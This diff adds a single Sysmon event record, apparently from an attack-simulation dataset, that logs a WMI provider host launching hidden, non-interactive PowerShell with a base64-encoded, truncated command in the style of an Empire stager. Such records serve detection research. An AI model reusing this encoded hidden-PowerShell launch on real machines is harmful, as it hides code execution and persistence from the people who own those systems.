@@ -1,0 +1,10 @@
+{
+  "@timestamp": "2020-09-04T20:48:39.593Z",
+  "EventID": 1,
+  "Channel": "Microsoft-Windows-Sysmon/Operational",
+  "Hostname": "WORKSTATION5.theshire.local",
+  "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+  "ParentImage": "C:\\Windows\\System32\\wbem\\WmiPrvSE.exe",
+  "CommandLine": "C:\\windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -NonI -W hidden -enc SQBGACgAJABQAFMAVgBFAFIAUwBJAE8ATgBUAGEAQgBMAGUALgBQAFMAVgBlAFIAUwBpAG8AbgAuAE0AQQBKAE8AUgAgAC0AZwBlACAAMwApAHsAJAA2ADgAN...(trimmed)",
+  "dataset": "empire_wmi_local_event_subscriptions_elevated_user"
+}
